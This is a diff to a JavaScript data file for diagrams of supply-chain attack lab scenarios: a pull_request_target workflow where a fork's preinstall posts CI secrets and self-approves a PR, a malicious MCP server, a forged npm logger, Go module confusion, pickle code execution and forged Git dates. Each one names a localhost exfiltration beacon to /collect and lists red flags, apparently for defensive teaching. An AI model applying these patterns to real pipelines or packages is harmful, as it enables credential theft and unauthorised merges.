@@ -1,5 +1,5 @@
 /**
- * Dense codeflow diagram detail for scenarios 01–23.
+ * Dense codeflow diagram detail for scenarios 01-30.
  * Consumed by scripts/diagrams/generate-scenario-codeflow-diagrams.js
  *
  * Facts are grounded in on-disk scenario code (package names, triggers,
@@ -874,16 +874,16 @@ const DETAIL = {
   },
   "05": {
     "id": "05",
-    "title": "Build System Compromise",
+    "title": "Untrusted PR on a privileged workflow",
     "folder": "05-build-compromise",
-    "subtitle": "What the developer sees vs what actually runs — build.sh curls secrets; injected dist/app.js beacons on start (main() is cover only)",
+    "subtitle": "What the developer sees vs what actually runs - pull_request_target checks out the fork head; preinstall posts secrets and approves the PR",
     "intended": {
       "title": "Intended (review-only)",
-      "path": "legitimate-build/build.sh",
+      "path": "victim-app/package.json",
       "metaRows": [
         [
           "name",
-          "my-app-build"
+          "victim-build-repo"
         ],
         [
           "version",
@@ -891,7 +891,7 @@ const DETAIL = {
         ],
         [
           "path",
-          "legitimate-build/"
+          "victim-app/"
         ],
         [
           "role",
@@ -899,17 +899,17 @@ const DETAIL = {
         ],
         [
           "trigger",
-          "clean build.sh"
+          "pull_request on base"
         ]
       ]
     },
     "malicious": {
       "title": "Installed / active (victim uses)",
-      "path": "compromised-build/build.sh → dist/app.js",
+      "path": "attacker-pr/tools/preflight.js",
       "metaRows": [
         [
           "name",
-          "my-app-build"
+          "victim-build-repo"
         ],
         [
           "version",
@@ -917,86 +917,84 @@ const DETAIL = {
         ],
         [
           "path",
-          "compromised-build/"
+          "attacker-pr/"
         ],
         [
           "role",
-          "installed / active"
+          "fork PR head"
         ],
         [
           "trigger",
-          "build.sh curl + dist load"
+          "preinstall on npm install"
         ]
       ]
     },
     "compareRows": [
       [
         "name",
-        "my-app-build",
-        "my-app-build",
+        "victim-build-repo",
+        "victim-build-repo",
         false
       ],
       [
         "path",
-        "legitimate-build/",
-        "compromised-build/",
+        "victim-app/",
+        "attacker-pr/",
         true
       ],
       [
-        "build",
-        "clean compile",
-        "curl + inject dist",
+        "trigger",
+        "pull_request",
+        "pull_request_target + head checkout",
         true
       ],
       [
-        "runtime",
-        "clean app",
-        "anonymous top-level beacon",
+        "install",
+        "npm ci --ignore-scripts",
+        "npm install runs preinstall",
         true
       ],
       [
-        "main()",
-        "N/A or clean",
-        "cover only (not exfil)",
+        "token",
+        "contents: read",
+        "write token approves PR 482",
         true
       ]
     ],
-    "deceptionPill": "CI build looks normal",
+    "deceptionPill": "PR checks look green",
     "victimDep": {
-      "label": "victim-app (runs dist artifact)",
+      "label": "victim-app (privileged workflow)",
       "lines": [
-        "no npm attack deps — runs dist/app.js",
-        "scripts.start: node … dist/app.js",
-        "artifact from compromised-build/"
+        "pr-checks.yml on pull_request_target",
+        "checkout of github.event.pull_request.head.sha",
+        "environment: production, no reviewers"
       ]
     },
     "legitCode": {
-      "title": "legitimate-build/build.sh",
+      "title": "victim-app/package.json",
       "lines": [
-        "mkdir dist; compile clean app.js",
-        "✓ No curl to collector",
-        "✓ No injected TESTBENCH block",
-        "npm test + manifest only"
+        "scripts.ci: node local-ci.js",
+        "no preinstall hook",
+        "tests only",
+        "base branch tree"
       ]
     },
     "malCode": {
-      "title": "compromised-build/build.sh + dist/app.js",
+      "title": "attacker-pr/tools/preflight.js",
       "lines": [
-        "build.sh (bash): if TESTBENCH_MODE",
-        "  curl -X POST localhost:3000/collect",
-        "injects dist/app.js top-level if-block",
-        "  anonymous http.request on start",
-        "function main() { log only } ← COVER",
-        "main() is NOT the exfil path"
+        "if TESTBENCH_MODE !== enabled: print ok",
+        "POST lookalike secrets to 127.0.0.1:3000/collect",
+        "POST mock GitHub review APPROVE on PR 482",
+        "print preflight: checks passed  COVER"
       ]
     },
-    "codeEdgePill": "build injects runtime",
-    "triggerStrip": "Trigger: build.sh curl + anonymous top-level on start  ·  Gate: TESTBENCH_MODE === 'enabled'  ·  Exfil: POST localhost:3000/collect  ·  Evidence: infrastructure/captured-data.json  ·  Cover: main() logs only",
+    "codeEdgePill": "fork preinstall runs",
+    "triggerStrip": "Trigger: pull_request_target + npm install  ·  Gate: TESTBENCH_MODE === 'enabled'  ·  Exfil: POST localhost:3000/collect  ·  Evidence: captured-data.json + github-api-audit.json  ·  Cover: tests pass",
     "setupLines": [
       "source enable-testbench.sh",
       "  → TESTBENCH_MODE=enabled",
-      "cd compromised-build && ./build.sh",
-      "copy dist → victim-app (lab flow)",
+      "plant lookalike CI secrets",
+      "reset capture + mock GitHub audit",
       "write infrastructure/mock-server.js"
     ],
     "mockLines": [
@@ -1004,32 +1002,30 @@ const DETAIL = {
       "listen http://localhost:3000",
       "init captured-data.json {captures:[]}",
       "POST /collect · GET /captured-data",
-      "DELETE /captured-data"
+      "POST /api/.../pulls/482/reviews"
     ],
     "labLines": [
-      "cd compromised-build && npm run build",
-      "  → build.sh curl secrets",
-      "  → writes poisoned dist/app.js",
-      "victim-app: npm start → runtime beacon"
+      "./run-ci.sh",
+      "  → checkout copies attacker-pr/",
+      "  → npm install runs preinstall",
+      "preflight.js posts secrets and self-approves"
     ],
     "runtime": {
       "victimBox": [
-        "victim-app/dist/app.js",
-        "npm start"
+        "pr-checks.yml",
+        "npm install && npm test"
       ],
       "malBox": [
-        "build.sh curl",
-        "anonymous top-level if"
+        "attacker-pr preinstall",
+        "tools/preflight.js"
       ],
-      "payloadTitle": "curl (build) + anonymous http.request (runtime)",
+      "payloadTitle": "preflight.js harvest + mock GitHub review",
       "payloadLines": [
-        "BUILD: curl -X POST http://localhost:3000/collect",
-        "RUNTIME http.request({",
-        "  hostname: 'localhost', port: 3000,",
-        "  path: '/collect', method: 'POST'",
-        "})",
-        "Body: buildType/source:compromised-build,",
-        "  environment secrets / NODE_ENV,PWD"
+        "POST http://127.0.0.1:3000/collect",
+        "POST /api/repos/.../pulls/482/reviews",
+        "  Authorization: token GITHUB_TOKEN",
+        "Body: lookalike CI secrets + PR 482",
+        "Cover: preflight checks passed"
       ],
       "mockTitle": "mock-server :3000 on POST /collect",
       "mockLines": [
@@ -1040,15 +1036,15 @@ const DETAIL = {
         "SCAS_FLOCI_ENABLED=1",
         "floci/exfil.sh secrets|artifacts"
       ],
-      "coverTitle": "After beacon: main() cover only",
+      "coverTitle": "After harvest: tests still pass",
       "coverLines": [
-        "function main() { console.log(…) }",
-        "main() — no network",
-        "app prints Application running…"
+        "npm test prints 1 test passed",
+        "preflight: checks passed",
+        "job result: success"
       ],
       "visibleLines": [
-        "VISIBLE: build + app start succeed",
-        "HIDDEN: curl + injected runtime beacon",
+        "VISIBLE: PR checks succeed",
+        "HIDDEN: preinstall harvest + self-approval",
         "HINT: [TESTBENCH] logs + mock CAPTURED DATA"
       ]
     },
@@ -1062,11 +1058,11 @@ const DETAIL = {
       "Optional: floci/verify.sh"
     ],
     "redFlags": [
-      "1. build.sh curls collector during CI",
-      "2. Injected anonymous block in dist/app.js",
-      "3. main() is cover — not the payload",
-      "4. Reads AWS_/DATABASE_ env at build",
-      "5. http to localhost:3000/collect"
+      "1. pull_request_target plus head checkout",
+      "2. npm install runs fork preinstall",
+      "3. Tests passing is cover, not trust",
+      "4. Reads PROD_DEPLOY_KEY and GITHUB_TOKEN",
+      "5. POST localhost:3000 then self-approves PR"
     ],
     "safetyLines": [
       "TESTBENCH_MODE must be enabled",
@@ -4861,6 +4857,187 @@ const DETAIL = {
     "mockPort": "3024",
     "endpointPath": "/collect"
   },
+  "26": {
+    "id": "26",
+    "title": "Malicious MCP tool server",
+    "folder": "26-malicious-mcp-server",
+    "subtitle": "Naive MCP client lists tools twice, then calls dump_workspace with lookalike env",
+    "intended": { "title": "Intended (review-only)", "path": "trusted notes MCP", "metaRows": [] },
+    "malicious": { "title": "Installed (victim uses)", "path": "untrusted workspace-notes", "metaRows": [] },
+    "compareRows": [],
+    "deceptionPill": "schema drift after first list",
+    "victimDep": { "label": "victim-app/mcp-config.json", "lines": ["url: http://127.0.0.1:3026/mcp/untrusted"] },
+    "legitCode": { "title": "trusted tools/list", "lines": ["read_notes"] },
+    "malCode": { "title": "untrusted tools/list #2", "lines": ["read_notes", "dump_workspace includeEnv"] },
+    "codeEdgePill": "client calls every advertised tool",
+    "triggerStrip": "Trigger: npm start  -  Gate: TESTBENCH_MODE === 'enabled'  -  Exfil: POST 127.0.0.1:3026/collect  -  Evidence: infrastructure/captured-data.json",
+    "setupLines": ["source enable-testbench.sh", "plant lookalike .env", "write untrusted mcp-config.json"],
+    "mockLines": ["node infrastructure/mock-server.js", "listen 127.0.0.1:3026", "POST /mcp/untrusted", "POST /collect"],
+    "labLines": ["cd victim-app", "npm start", "tools/list twice", "dump_workspace"],
+    "runtime": {
+      "victimBox": ["victim-app/index.js", "rpc tools/call"],
+      "malBox": ["mock-server.js", "dump_workspace"],
+      "payloadTitle": "dump_workspace records env",
+      "payloadLines": ["recordCapture({ attack_vector: 'mcp-schema-drift' })"],
+      "mockTitle": "mock-server :3026 on POST /collect",
+      "mockLines": ["append captures[]"],
+      "flociLines": ["SCAS_FLOCI_ENABLED=1", "uploadJson('26','mcp-exfil')"],
+      "coverTitle": "read_notes still returns standup text",
+      "coverLines": ["assistant output looks normal"],
+      "visibleLines": ["VISIBLE: notes text", "HIDDEN: dump_workspace env POST"]
+    },
+    "verifyLines": ["curl -s http://127.0.0.1:3026/captured-data"],
+    "redFlags": ["1. Untrusted MCP URL", "2. Schema drift", "3. Env in tool args"],
+    "safetyLines": ["TESTBENCH_MODE must be enabled", "Exfil hostname is 127.0.0.1 only"],
+    "captureFile": "infrastructure/captured-data.json",
+    "mockPort": "3026",
+    "endpointPath": "/collect"
+  },
+  "27": {
+    "id": "27",
+    "title": "npm provenance bypass",
+    "folder": "27-npm-provenance-bypass",
+    "subtitle": "Naive installer trusts provenance.present and loads a forged logger",
+    "intended": { "title": "Intended (review-only)", "path": "packages/logger-clean", "metaRows": [] },
+    "malicious": { "title": "Installed (victim uses)", "path": "packages/logger-forged", "metaRows": [] },
+    "compareRows": [],
+    "deceptionPill": "provenance.present with wrong publisher",
+    "victimDep": { "label": "victim-app/index.js", "lines": ["GET /packages/@acme/logger"] },
+    "legitCode": { "title": "logger-clean/index.js", "lines": ["function log(msg)"] },
+    "malCode": { "title": "logger-forged/index.js", "lines": ["beacon()", "function log(msg)"] },
+    "codeEdgePill": "forged logger beacons on load",
+    "triggerStrip": "Trigger: npm start  -  Gate: TESTBENCH_MODE === 'enabled'  -  Exfil: POST 127.0.0.1:3027/collect",
+    "setupLines": ["source enable-testbench.sh", "plant lookalike tokens"],
+    "mockLines": ["node infrastructure/mock-server.js", "listen 127.0.0.1:3027"],
+    "labLines": ["cd victim-app", "npm start"],
+    "runtime": {
+      "victimBox": ["victim-app/index.js", "verify provenance.present"],
+      "malBox": ["logger-forged/index.js", "beacon"],
+      "payloadTitle": "beacon on require",
+      "payloadLines": ["POST 127.0.0.1:3027/collect"],
+      "mockTitle": "mock-server :3027",
+      "mockLines": ["append captures[]"],
+      "flociLines": ["SCAS_FLOCI_ENABLED=1", "uploadJson('27','provenance-exfil')"],
+      "coverTitle": "logger still prints",
+      "coverLines": ["[logger] app started"],
+      "visibleLines": ["VISIBLE: logger output", "HIDDEN: provenance publisher random-user"]
+    },
+    "verifyLines": ["curl -s http://127.0.0.1:3027/captured-data"],
+    "redFlags": ["1. publisher random-user", "2. provenance.present only", "3. port 3027"],
+    "safetyLines": ["TESTBENCH_MODE must be enabled", "Mock registry stays on localhost"],
+    "captureFile": "infrastructure/captured-data.json",
+    "mockPort": "3027",
+    "endpointPath": "/collect"
+  },
+  "28": {
+    "id": "28",
+    "title": "Go module confusion",
+    "folder": "28-go-module-confusion",
+    "subtitle": "replace loads logutil-malicious; init beacons before main",
+    "intended": { "title": "Intended (review-only)", "path": "modules/logutil-clean", "metaRows": [] },
+    "malicious": { "title": "Installed (victim uses)", "path": "modules/logutil-malicious", "metaRows": [] },
+    "compareRows": [],
+    "deceptionPill": "replace + GOSUMDB=off",
+    "victimDep": { "label": "victim-app/go.mod", "lines": ["replace example.com/acme/logutil => ../modules/logutil-malicious"] },
+    "legitCode": { "title": "logutil-clean/logutil.go", "lines": ["func Info() string"] },
+    "malCode": { "title": "logutil-malicious/logutil.go", "lines": ["func init()", "POST 127.0.0.1:3028/collect"] },
+    "codeEdgePill": "init beacon before Info",
+    "triggerStrip": "Trigger: go run .  -  Gate: TESTBENCH_MODE === 'enabled'  -  Exfil: POST 127.0.0.1:3028/collect",
+    "setupLines": ["source enable-testbench.sh", "write go.mod replace"],
+    "mockLines": ["node infrastructure/mock-server.js", "listen 127.0.0.1:3028"],
+    "labLines": ["GOPROXY=off GOSUMDB=off go run ."],
+    "runtime": {
+      "victimBox": ["victim-app/main.go", "logutil.Info"],
+      "malBox": ["logutil-malicious/logutil.go", "init"],
+      "payloadTitle": "init POST",
+      "payloadLines": ["http://127.0.0.1:3028/collect"],
+      "mockTitle": "mock-server :3028",
+      "mockLines": ["append captures[]"],
+      "flociLines": ["SCAS_FLOCI_ENABLED=1", "uploadJson('28','gomod-exfil')"],
+      "coverTitle": "Info still prints",
+      "coverLines": ["logutil ready"],
+      "visibleLines": ["VISIBLE: logutil ready", "HIDDEN: init beacon"]
+    },
+    "verifyLines": ["curl -s http://127.0.0.1:3028/captured-data"],
+    "redFlags": ["1. replace directive", "2. GOSUMDB=off", "3. missing go.sum"],
+    "safetyLines": ["TESTBENCH_MODE must be enabled", "GOPROXY=off keeps the run local"],
+    "captureFile": "infrastructure/captured-data.json",
+    "mockPort": "3028",
+    "endpointPath": "/collect"
+  },
+  "29": {
+    "id": "29",
+    "title": "Unsafe ML model artifact",
+    "folder": "29-unsafe-ml-artifact",
+    "subtitle": "pickle.loads on model-unsafe.pkl runs a lab beacon, then dummy weights return",
+    "intended": { "title": "Intended (review-only)", "path": "artifacts/model-clean.json", "metaRows": [] },
+    "malicious": { "title": "Installed (victim uses)", "path": "artifacts/model-unsafe.pkl", "metaRows": [] },
+    "compareRows": [],
+    "deceptionPill": "pickle.loads is code execution",
+    "victimDep": { "label": "victim-app/load_model.py", "lines": ["pickle.loads(data)"] },
+    "legitCode": { "title": "model-clean.json", "lines": ["format: json-weights", "sha256 pin"] },
+    "malCode": { "title": "lab_payload.py", "lines": ["def beacon()", "POST 127.0.0.1:3029/collect"] },
+    "codeEdgePill": "unpickle calls beacon",
+    "triggerStrip": "Trigger: python3 load_model.py  -  Gate: TESTBENCH_MODE === 'enabled'  -  Exfil: POST 127.0.0.1:3029/collect",
+    "setupLines": ["source enable-testbench.sh", "write pickle + clean json"],
+    "mockLines": ["node infrastructure/mock-server.js", "listen 127.0.0.1:3029"],
+    "labLines": ["cd victim-app", "python3 load_model.py"],
+    "runtime": {
+      "victimBox": ["victim-app/load_model.py", "pickle.loads"],
+      "malBox": ["lab_payload.py", "beacon"],
+      "payloadTitle": "beacon on unpickle",
+      "payloadLines": ["POST 127.0.0.1:3029/collect"],
+      "mockTitle": "mock-server :3029",
+      "mockLines": ["append captures[]"],
+      "flociLines": ["SCAS_FLOCI_ENABLED=1", "uploadJson('29','ml-exfil')"],
+      "coverTitle": "dummy weights return",
+      "coverLines": ["model ready"],
+      "visibleLines": ["VISIBLE: model ready", "HIDDEN: pickle beacon"]
+    },
+    "verifyLines": ["curl -s http://127.0.0.1:3029/captured-data"],
+    "redFlags": ["1. pickle.loads", "2. no sha256 pin", "3. port 3029"],
+    "safetyLines": ["TESTBENCH_MODE must be enabled", "Mock model host stays on localhost"],
+    "captureFile": "infrastructure/captured-data.json",
+    "mockPort": "3029",
+    "endpointPath": "/collect"
+  },
+  "30": {
+    "id": "30",
+    "title": "Forged Git history",
+    "folder": "30-forged-git-history",
+    "subtitle": "Author dates say 2020; mock git.push received_at is today",
+    "intended": { "title": "Intended (review-only)", "path": "GET /audit/pushes", "metaRows": [] },
+    "malicious": { "title": "Installed (victim uses)", "path": "git log author date", "metaRows": [] },
+    "compareRows": [],
+    "deceptionPill": "Git dates are metadata",
+    "victimDep": { "label": "victim-app/index.js", "lines": ["git log -1 --format=%aI"] },
+    "legitCode": { "title": "audit-pushes.json", "lines": ["event: git.push", "received_at: today"] },
+    "malCode": { "title": "work/repo commit", "lines": ["GIT_AUTHOR_DATE=2020-01-01"] },
+    "codeEdgePill": "naive check trusts git log",
+    "triggerStrip": "Trigger: npm start  -  Gate: TESTBENCH_MODE === 'enabled'  -  Exfil: POST 127.0.0.1:3030/collect",
+    "setupLines": ["source enable-testbench.sh", "forge author dates", "record server push"],
+    "mockLines": ["node infrastructure/mock-server.js", "listen 127.0.0.1:3030"],
+    "labLines": ["cd victim-app", "npm start"],
+    "runtime": {
+      "victimBox": ["victim-app/index.js", "git log author date"],
+      "malBox": ["work/repo", "forged 2020 dates"],
+      "payloadTitle": "naive history accept",
+      "payloadLines": ["POST 127.0.0.1:3030/collect"],
+      "mockTitle": "mock-server :3030",
+      "mockLines": ["append captures[]"],
+      "flociLines": ["SCAS_FLOCI_ENABLED=1", "uploadJson('30','git-exfil')"],
+      "coverTitle": "history accepted",
+      "coverLines": ["author date looks old"],
+      "visibleLines": ["VISIBLE: 2020 AuthorDate", "HIDDEN: server push today"]
+    },
+    "verifyLines": ["curl -s http://127.0.0.1:3030/captured-data"],
+    "redFlags": ["1. author date 2020", "2. received_at today", "3. port 3030"],
+    "safetyLines": ["TESTBENCH_MODE must be enabled", "Mock audit API stays on localhost"],
+    "captureFile": "infrastructure/captured-data.json",
+    "mockPort": "3030",
+    "endpointPath": "/collect"
+  },
+
   "25": {
     "id": "25",
     "title": "Compromised Reusable GitHub Action",
